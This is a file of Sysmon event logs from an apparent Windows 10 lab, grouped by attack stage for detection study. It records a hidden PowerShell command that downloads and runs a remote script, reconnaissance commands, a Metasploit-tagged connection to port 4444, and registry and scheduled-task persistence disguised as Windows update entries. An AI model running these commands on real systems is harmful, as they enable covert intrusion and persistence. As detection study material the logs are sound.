@@ -1,0 +1,531 @@
+1. Download and execution
+07/23/2026 05:49:16.867 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=1
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11898
+Keywords=None
+TaskCategory=Process Create (rule: ProcessCreate)
+OpCode=Info
+Message=Process Create:
+RuleName: -
+UtcTime: 2026-07-23 12:19:16.756
+ProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ProcessId: 12876
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Windows PowerShell
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: PowerShell.EXE
+CommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.0.2.15:8080/runner.ps1')"
+CurrentDirectory: C:\Users\vboxuser\
+User: WINDOWS10\vboxuser
+LogonGuid: {a802fc0f-f334-6a61-52fd-130000000000}
+LogonId: 0x13FD52
+TerminalSessionId: 1
+IntegrityLevel: Medium
+Hashes: MD5=6726185B70B5ADF05E8A1A1DF82EBF30,SHA256=64DD55E1C2373DEED25C2776F553C632E58C45E56A0E4639DFD54EE97EAB9C19,IMPHASH=E3007C8E0098D06ABF617EEE6F0C5ABD
+ParentProcessGuid: {a802fc0f-fb30-6a61-6503-000000000c00}
+ParentProcessId: 2976
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" 
+ParentUser: WINDOWS10\vboxuser
+2. Reconnasisance
+a) 07/23/2026 05:49:33.307 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=1
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11915
+Keywords=None
+TaskCategory=Process Create (rule: ProcessCreate)
+OpCode=Info
+Message=Process Create:
+RuleName: -
+UtcTime: 2026-07-23 12:19:33.303
+ProcessGuid: {a802fc0f-06d5-6a62-0a05-000000000c00}
+ProcessId: 11952
+Image: C:\Windows\System32\tasklist.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Lists the current running tasks
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: tasklist.exe
+CommandLine: "C:\Windows\system32\tasklist.exe" /v
+CurrentDirectory: C:\Users\vboxuser\
+User: WINDOWS10\vboxuser
+LogonGuid: {a802fc0f-f334-6a61-52fd-130000000000}
+LogonId: 0x13FD52
+TerminalSessionId: 1
+IntegrityLevel: Medium
+Hashes: MD5=D0A49A170E13D7F6AEBBEFED9DF88AAA,SHA256=BE7241A74FE9A9D30E0631E41533A362B21C8F7AAE3E5B6AD319CC15C024EC3F,IMPHASH=4C8D21C644C980DB3FF94E27BAD14C18
+ParentProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ParentProcessId: 12876
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.0.2.15:8080/runner.ps1')"
+ParentUser: WINDOWS10\vboxuser
+ 
+b) 07/23/2026 05:49:33.123 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=1
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11914
+Keywords=None
+TaskCategory=Process Create (rule: ProcessCreate)
+OpCode=Info
+Message=Process Create:
+RuleName: -
+UtcTime: 2026-07-23 12:19:33.120
+ProcessGuid: {a802fc0f-06d5-6a62-0905-000000000c00}
+ProcessId: 11532
+Image: C:\Windows\System32\ARP.EXE
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: TCP/IP Arp Command
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: arp.exe
+CommandLine: "C:\Windows\system32\ARP.EXE" -a
+CurrentDirectory: C:\Users\vboxuser\
+User: WINDOWS10\vboxuser
+LogonGuid: {a802fc0f-f334-6a61-52fd-130000000000}
+LogonId: 0x13FD52
+TerminalSessionId: 1
+IntegrityLevel: Medium
+Hashes: MD5=2AF1B2C042B83437A4BE82B19749FA98,SHA256=7B79171410482F410B7572C58EDB7FD39326F7150C7C6882249B1CF9D7C970F0,IMPHASH=48A4D83E58F21E6758C9F94526FBB940
+ParentProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ParentProcessId: 12876
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.0.2.15:8080/runner.ps1')"
+ParentUser: WINDOWS10\vboxuser
+
+c) 07/23/2026 05:49:32.910 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=1
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11913
+Keywords=None
+TaskCategory=Process Create (rule: ProcessCreate)
+OpCode=Info
+Message=Process Create:
+RuleName: -
+UtcTime: 2026-07-23 12:19:32.906
+ProcessGuid: {a802fc0f-06d4-6a62-0805-000000000c00}
+ProcessId: 13784
+Image: C:\Windows\System32\NETSTAT.EXE
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: TCP/IP Netstat Command
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: netstat.exe
+CommandLine: "C:\Windows\system32\NETSTAT.EXE" -ano
+CurrentDirectory: C:\Users\vboxuser\
+User: WINDOWS10\vboxuser
+LogonGuid: {a802fc0f-f334-6a61-52fd-130000000000}
+LogonId: 0x13FD52
+TerminalSessionId: 1
+IntegrityLevel: Medium
+Hashes: MD5=7FDDD6681EA81CE26E64452336F479E6,SHA256=B094E827AF70241D71BED9767EC1A254FDC4164A646B2BA4C7105CD783ADBA0D,IMPHASH=F495C58FFEE3A623AD7AAA6BE78756D5
+ParentProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ParentProcessId: 12876
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.0.2.15:8080/runner.ps1')"
+ParentUser: WINDOWS10\vboxuser
+
+d) 07/23/2026 05:49:32.728 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=1
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11912
+Keywords=None
+TaskCategory=Process Create (rule: ProcessCreate)
+OpCode=Info
+Message=Process Create:
+RuleName: -
+UtcTime: 2026-07-23 12:19:32.726
+ProcessGuid: {a802fc0f-06d4-6a62-0705-000000000c00}
+ProcessId: 14128
+Image: C:\Windows\System32\ipconfig.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: IP Configuration Utility
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: ipconfig.exe
+CommandLine: "C:\Windows\system32\ipconfig.exe" /all
+CurrentDirectory: C:\Users\vboxuser\
+User: WINDOWS10\vboxuser
+LogonGuid: {a802fc0f-f334-6a61-52fd-130000000000}
+LogonId: 0x13FD52
+TerminalSessionId: 1
+IntegrityLevel: Medium
+Hashes: MD5=62F170FB07FDBB79CEB7147101406EB8,SHA256=53E000F5AA9B3A00934319DB8080BB99CB323BF48FC628A64F75D7847C265606,IMPHASH=1002D523645A81BC52877D82D9E88417
+ParentProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ParentProcessId: 12876
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.0.2.15:8080/runner.ps1')"
+ParentUser: WINDOWS10\vboxuser
+
+e) 07/23/2026 05:49:32.556 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=1
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11910
+Keywords=None
+TaskCategory=Process Create (rule: ProcessCreate)
+OpCode=Info
+Message=Process Create:
+RuleName: -
+UtcTime: 2026-07-23 12:19:32.552
+ProcessGuid: {a802fc0f-06d4-6a62-0505-000000000c00}
+ProcessId: 13708
+Image: C:\Windows\System32\net.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Net Command
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: net.exe
+CommandLine: "C:\Windows\system32\net.exe" localgroup administrators
+CurrentDirectory: C:\Users\vboxuser\
+User: WINDOWS10\vboxuser
+LogonGuid: {a802fc0f-f334-6a61-52fd-130000000000}
+LogonId: 0x13FD52
+TerminalSessionId: 1
+IntegrityLevel: Medium
+Hashes: MD5=0BD94A338EEA5A4E1F2830AE326E6D19,SHA256=9F376759BCBCD705F726460FC4A7E2B07F310F52BAA73CAAAAA124FDDBDF993E,IMPHASH=57F0C47AE2A1A2C06C8B987372AB0B07
+ParentProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ParentProcessId: 12876
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.0.2.15:8080/runner.ps1')"
+ParentUser: WINDOWS10\vboxuser
+
+f) 07/23/2026 05:49:32.290 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=1
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11908
+Keywords=None
+TaskCategory=Process Create (rule: ProcessCreate)
+OpCode=Info
+Message=Process Create:
+RuleName: -
+UtcTime: 2026-07-23 12:19:32.288
+ProcessGuid: {a802fc0f-06d4-6a62-0305-000000000c00}
+ProcessId: 3112
+Image: C:\Windows\System32\net.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Net Command
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: net.exe
+CommandLine: "C:\Windows\system32\net.exe" user
+CurrentDirectory: C:\Users\vboxuser\
+User: WINDOWS10\vboxuser
+LogonGuid: {a802fc0f-f334-6a61-52fd-130000000000}
+LogonId: 0x13FD52
+TerminalSessionId: 1
+IntegrityLevel: Medium
+Hashes: MD5=0BD94A338EEA5A4E1F2830AE326E6D19,SHA256=9F376759BCBCD705F726460FC4A7E2B07F310F52BAA73CAAAAA124FDDBDF993E,IMPHASH=57F0C47AE2A1A2C06C8B987372AB0B07
+ParentProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ParentProcessId: 12876
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.0.2.15:8080/runner.ps1')"
+ParentUser: WINDOWS10\vboxuser
+
+g) 07/23/2026 05:49:27.323 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=1
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11907
+Keywords=None
+TaskCategory=Process Create (rule: ProcessCreate)
+OpCode=Info
+Message=Process Create:
+RuleName: -
+UtcTime: 2026-07-23 12:19:27.319
+ProcessGuid: {a802fc0f-06cf-6a62-0005-000000000c00}
+ProcessId: 15224
+Image: C:\Windows\System32\systeminfo.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Displays system information
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: sysinfo.exe
+CommandLine: "C:\Windows\system32\systeminfo.exe"
+CurrentDirectory: C:\Users\vboxuser\
+User: WINDOWS10\vboxuser
+LogonGuid: {a802fc0f-f334-6a61-52fd-130000000000}
+LogonId: 0x13FD52
+TerminalSessionId: 1
+IntegrityLevel: Medium
+Hashes: MD5=EE309A9C61511E907D87B10EF226FDCD,SHA256=6F87CAA51BDEA802045BB281FC2686A3C76364C26A3FFE6C2CCAC4AF5F9DB37B,IMPHASH=C7C3DF13F22D7A13802E6509367A5830
+ParentProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ParentProcessId: 12876
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.0.2.15:8080/runner.ps1')"
+ParentUser: WINDOWS10\vboxuser
+
+
+h) 07/23/2026 05:49:26.781 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=1
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11906
+Keywords=None
+TaskCategory=Process Create (rule: ProcessCreate)
+OpCode=Info
+Message=Process Create:
+RuleName: -
+UtcTime: 2026-07-23 12:19:26.779
+ProcessGuid: {a802fc0f-06ce-6a62-ff04-000000000c00}
+ProcessId: 7452
+Image: C:\Windows\System32\whoami.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: whoami - displays logged on user information
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: whoami.exe
+CommandLine: "C:\Windows\system32\whoami.exe" /groups
+CurrentDirectory: C:\Users\vboxuser\
+User: WINDOWS10\vboxuser
+LogonGuid: {a802fc0f-f334-6a61-52fd-130000000000}
+LogonId: 0x13FD52
+TerminalSessionId: 1
+IntegrityLevel: Medium
+Hashes: MD5=A4A6924F3EAF97981323703D38FD99C4,SHA256=1D4902A04D99E8CCBFE7085E63155955FEE397449D386453F6C452AE407B8743,IMPHASH=7FF0758B766F747CE57DFAC70743FB88
+ParentProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ParentProcessId: 12876
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.0.2.15:8080/runner.ps1')"
+ParentUser: WINDOWS10\vboxuser
+i) 07/23/2026 05:49:26.575 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=1
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11905
+Keywords=None
+TaskCategory=Process Create (rule: ProcessCreate)
+OpCode=Info
+Message=Process Create:
+RuleName: -
+UtcTime: 2026-07-23 12:19:26.567
+ProcessGuid: {a802fc0f-06ce-6a62-fe04-000000000c00}
+ProcessId: 5320
+Image: C:\Windows\System32\whoami.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: whoami - displays logged on user information
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: whoami.exe
+CommandLine: "C:\Windows\system32\whoami.exe" /priv
+CurrentDirectory: C:\Users\vboxuser\
+User: WINDOWS10\vboxuser
+LogonGuid: {a802fc0f-f334-6a61-52fd-130000000000}
+LogonId: 0x13FD52
+TerminalSessionId: 1
+IntegrityLevel: Medium
+Hashes: MD5=A4A6924F3EAF97981323703D38FD99C4,SHA256=1D4902A04D99E8CCBFE7085E63155955FEE397449D386453F6C452AE407B8743,IMPHASH=7FF0758B766F747CE57DFAC70743FB88
+ParentProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ParentProcessId: 12876
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.0.2.15:8080/runner.ps1')"
+ParentUser: WINDOWS10\vboxuser
+
+j) 07/23/2026 05:49:26.310 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=1
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11903
+Keywords=None
+TaskCategory=Process Create (rule: ProcessCreate)
+OpCode=Info
+Message=Process Create:
+RuleName: -
+UtcTime: 2026-07-23 12:19:26.308
+ProcessGuid: {a802fc0f-06ce-6a62-fd04-000000000c00}
+ProcessId: 13412
+Image: C:\Windows\System32\whoami.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: whoami - displays logged on user information
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: whoami.exe
+CommandLine: "C:\Windows\system32\whoami.exe"
+CurrentDirectory: C:\Users\vboxuser\
+User: WINDOWS10\vboxuser
+LogonGuid: {a802fc0f-f334-6a61-52fd-130000000000}
+LogonId: 0x13FD52
+TerminalSessionId: 1
+IntegrityLevel: Medium
+Hashes: MD5=A4A6924F3EAF97981323703D38FD99C4,SHA256=1D4902A04D99E8CCBFE7085E63155955FEE397449D386453F6C452AE407B8743,IMPHASH=7FF0758B766F747CE57DFAC70743FB88
+ParentProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ParentProcessId: 12876
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.0.2.15:8080/runner.ps1')"
+ParentUser: WINDOWS10\vboxuser
+
+
+
+
+3. Exfiltration
+07/23/2026 05:50:01.989 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=3
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11924
+Keywords=None
+TaskCategory=Network connection detected (rule: NetworkConnect)
+OpCode=Info
+Message=Network connection detected:
+RuleName: Alert,Metasploit
+UtcTime: 2026-07-23 12:20:53.237
+ProcessGuid: {00000000-0000-0000-0000-000000000000}
+ProcessId: 12876
+Image: <unknown process>
+User: -
+Protocol: tcp
+Initiated: true
+SourceIsIpv6: false
+SourceIp: 10.0.2.3
+SourceHostname: Windows10
+SourcePort: 54675
+SourcePortName: -
+DestinationIsIpv6: false
+DestinationIp: 10.0.2.15
+DestinationHostname: -
+DestinationPort: 4444
+DestinationPortName: -
+4. Persistence — Registry
+07/23/2026 05:50:00.554 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=13
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11922
+Keywords=None
+TaskCategory=Registry value set (rule: RegistryEvent)
+OpCode=Info
+Message=Registry value set:
+RuleName: T1060,RunKey
+EventType: SetValue
+UtcTime: 2026-07-23 12:20:00.390
+ProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ProcessId: 12876
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+TargetObject: HKU\S-1-5-21-134318151-1484639334-2794667223-1000\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\WindowsUpdateHelper
+Details: powershell.exe -WindowStyle Hidden -Command "Start-Sleep 10; whoami > C:\Users\Public\reg_persist.txt"
+User: WINDOWS10\vboxuser
+5. Persistence — Scheduled Task
+07/23/2026 05:50:00.575 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=1
+EventType=4
+ComputerName=Windows10
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=11923
+Keywords=None
+TaskCategory=Process Create (rule: ProcessCreate)
+OpCode=Info
+Message=Process Create:
+RuleName: -
+UtcTime: 2026-07-23 12:20:00.572
+ProcessGuid: {a802fc0f-06f0-6a62-1105-000000000c00}
+ProcessId: 15108
+Image: C:\Windows\System32\schtasks.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Task Scheduler Configuration Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: schtasks.exe
+CommandLine: "C:\Windows\system32\schtasks.exe" /create /tn WindowsUpdateCheck /tr "powershell.exe -WindowStyle Hidden -Command "whoami > C:\Users\Public\task_persist.txt"" /sc onlogon /f
+CurrentDirectory: C:\Users\vboxuser\
+User: WINDOWS10\vboxuser
+LogonGuid: {a802fc0f-f334-6a61-52fd-130000000000}
+LogonId: 0x13FD52
+TerminalSessionId: 1
+IntegrityLevel: Medium
+Hashes: MD5=D4DA03B7BB20B7E4F1B762A365D4DD4F,SHA256=9A80453518078BADF0679B0CF30F50A83163E5264A2665C6052CC27F168C50F2,IMPHASH=ECCE05491F2E8F279F4790BCB1318C05
+ParentProcessGuid: {a802fc0f-06c4-6a62-f904-000000000c00}
+ParentProcessId: 12876
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.0.2.15:8080/runner.ps1')"
+ParentUser: WINDOWS10\vboxuser
